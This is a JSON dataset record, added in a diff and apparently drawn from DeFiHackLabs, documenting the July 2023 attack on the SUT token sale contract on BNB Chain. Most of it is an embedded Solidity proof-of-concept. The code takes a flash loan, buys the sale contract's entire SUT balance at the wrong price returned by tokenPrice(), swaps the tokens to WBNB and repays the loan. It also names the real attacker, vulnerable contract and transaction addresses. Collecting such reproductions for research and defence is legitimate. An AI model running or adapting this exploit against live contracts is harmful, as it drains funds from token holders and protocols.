@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20230701_sut",
+  "slug": "sut_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "SUT",
+  "attack_date": "2023-07-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "SUT - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~8K USD$\n// Attacker : https://bscscan.com/address/0x547fb3db0f13eed5d3ff930a0b61ae35b173b4b5\n// Attack Contract : https://bscscan.com/address/0x9be508ce41ae5795e1ebc247101c40da7d5742db\n// Vulnerable Contract : https://bscscan.com/address/0xf075c5c7ba59208c0b9c41afccd1f60da9ec9c37\n// Attack Tx : https://bscscan.com/tx/0xfa1ece5381b9e2b2b83cb10faefde7632ca411bb38dd6bafe1f1140b1360f6ae\n\n// @Analysis\n// https://twitter.com/bulu4477/status/1682983956080377857\n\ninterface IUniswapV3Router {\n    struct ExactInputSingleParams {\n        address tokenIn;\n        address tokenOut;\n        uint24 fee;\n        address recipient;\n        uint256 amountIn;\n        uint256 amountOutMinimum;\n        uint160 sqrtPriceLimitX96;\n    }\n\n    function exactInputSingle(\n        ExactInputSingleParams memory params\n    ) external payable returns (uint256 amountOut);\n}\n\ninterface ISUTTokenSale {\n    function tokenPrice() external view returns (uint256);\n\n    function buyTokens(\n        uint256 _numberOfTokens\n    ) external payable;\n}\n\ncontract SUTTest is Test {\n    IWBNB WBNB = IWBNB(payable(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c));\n    IERC20 SUT = IERC20(0x70E1bc7E53EAa96B74Fad1696C29459829509bE2);\n    IUniswapV3Router Router = IUniswapV3Router(0x13f4EA83D0bd40E75C8222255bc855a974568Dd4);\n    IDPPOracle DPPOracle = IDPPOracle(0xFeAFe253802b77456B4627F8c2306a9CeBb5d681);\n    ISUTTokenSale SUTTokenSale = ISUTTokenSale(0xF075c5C7BA59208c0B9c41afcCd1f60da9EC9c37);\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 30_165_901);\n        cheats.label(address(WBNB), \"WBNB\");\n        cheats.label(address(SUT), \"SUT\");\n        cheats.label(address(Router), \"Router\");\n        cheats.label(address(DPPOracle), \"DPPOracle\");\n        cheats.label(address(SUTTokenSale), \"SUTTokenSale\");\n    }\n\n    function testExploit() public {\n        // Start with 0 BNB\n        deal(address(this), 0 ether);\n        // Take 10 WBNB loan\n        DPPOracle.flashLoan(10e18, 0, address(this), new bytes(1));\n\n        emit log_named_decimal_uint(\n            \"Attacker WBNB balance after exploit\", WBNB.balanceOf(address(this)), WBNB.decimals()\n        );\n    }\n\n    function DPPFlashLoanCall(address sender, uint256 baseAmount, uint256 quoteAmount, bytes calldata data) external {\n        SUT.approve(address(Router), type(uint256).max);\n        WBNB.withdraw(10e18);\n\n        emit log_named_uint(\"Incorrect SUT token price returned from tokenPrice() function\", SUTTokenSale.tokenPrice());\n\n        SUTTokenSale.buyTokens{value: 6.855184233076263744 ether}(SUT.balanceOf(address(SUTTokenSale)));\n\n        emit log_named_decimal_uint(\"Buyed number of SUT tokens\", SUT.balanceOf(address(this)), 18);\n\n        // Swap all SUT tokens to WBNB\n        SUTToWBNB();\n\n        // Wrap the remaining BNB (after buying SUT tokens) to WBNB\n        WBNB.deposit{value: address(this).balance}();\n\n        // Repaying flashloan\n        WBNB.transfer(address(DPPOracle), baseAmount);\n    }\n\n    receive() external payable {}\n\n    function SUTToWBNB() internal {\n        IUniswapV3Router.ExactInputSingleParams memory params = IUniswapV3Router.ExactInputSingleParams({\n            tokenIn: address(SUT),\n            tokenOut: address(WBNB),\n            fee: 2500,\n            recipient: address(this),\n            amountIn: SUT.balanceOf(address(this)),\n            amountOutMinimum: 0,\n            sqrtPriceLimitX96: 0\n        });\n        Router.exactInputSingle(params);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-07/SUT_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/bulu4477/status/1682983956080377857"
+    ]
+  }
+}
